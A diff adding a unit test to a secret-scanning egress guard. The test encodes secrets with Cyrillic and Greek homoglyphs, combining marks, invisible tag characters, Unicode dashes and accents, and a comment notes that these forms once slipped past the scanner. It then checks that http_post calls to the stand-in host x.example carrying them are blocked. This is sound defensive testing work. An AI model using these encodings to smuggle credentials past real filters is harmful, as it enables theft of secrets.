@@ -670,6 +670,56 @@ class TestEncodedSecrets(GuardCase):
         ):
             self.assertEqual(scan_secrets(payload), [])
 
+    def test_scan_secrets_unicode_confusables(self):
+        # Forms reproduced as allowed before v0.21.28: Cyrillic and
+        # Greek homoglyphs, combining marks and variation selectors
+        # between characters, invisible tag characters spelling the
+        # whole secret, a Unicode minus for the dash, and accented
+        # letters all slipped past the shape scan, because NFKC folds
+        # neither across scripts nor accents to their base letter.
+        forms = {
+            "cyrillic": SECRET.replace("k", "\u043a").replace(
+                "A", "\u0410"),
+            "greek_akia": "\u0391KIAIOSFODNN7EXAMPLE",
+            "combining_marks": "".join(c + "\u0301" for c in SECRET),
+            "variation_selectors": "".join(
+                c + "\ufe0f" for c in SECRET),
+            "tag_characters": "".join(
+                chr(0xE0000 + ord(c)) for c in SECRET),
+            "unicode_dash": SECRET.replace("-", "\u2212"),
+            "accented": SECRET.replace("s", "\u015b").replace(
+                "A", "\u00c1"),
+        }
+        for name, payload in forms.items():
+            with self.subTest(encoding=name):
+                self.assertTrue(scan_secrets(payload))
+                with self.assertRaises(Blocked):
+                    self.guard.call("http_post",
+                                    url="https://x.example", body=payload)
+        self.assertEqual(self.guard.egress_log, [])
+        # Known values with no shape are caught folded too, and
+        # ordinary Russian, Greek, and accented prose stays allowed.
+        password = "hunter2correcthorse"
+        self.assertTrue(scan_secrets(
+            password.replace("o", "\u043e").replace("e", "\u0435"),
+            (password,)))
+        self.assertTrue(scan_secrets(
+            "".join(chr(0xE0000 + ord(c)) for c in password),
+            (password,)))
+        for payload in (
+            "\u043f\u0440\u0438\u0432\u0435\u0442 \u043c\u0438\u0440, "
+            "\u043a\u0430\u043a \u0434\u0435\u043b\u0430 "
+            "\u0441\u0435\u0433\u043e\u0434\u043d\u044f",
+            "\u039a\u03b1\u03bb\u03b7\u03bc\u03ad\u03c1\u03b1 "
+            "\u03ba\u03cc\u03c3\u03bc\u03b5, \u03c4\u03b9 "
+            "\u03ba\u03ac\u03bd\u03b5\u03c4\u03b5 "
+            "\u03c3\u03ae\u03bc\u03b5\u03c1\u03b1",
+            "caf\u00e9 \u2014 na\u00efve fa\u00e7ade, "
+            "r\u00e9sum\u00e9 attached",
+            "deploy finished, all 42 tests passed \u2705\ufe0f",
+        ):
+            self.assertEqual(scan_secrets(payload), [])
+
     def test_scan_secrets_compression_and_layered_encodings(self):
         # Forms reproduced as allowed before v0.21.17: compression
         # under an encoding, base85/ascii85, octal escapes, UTF-16,
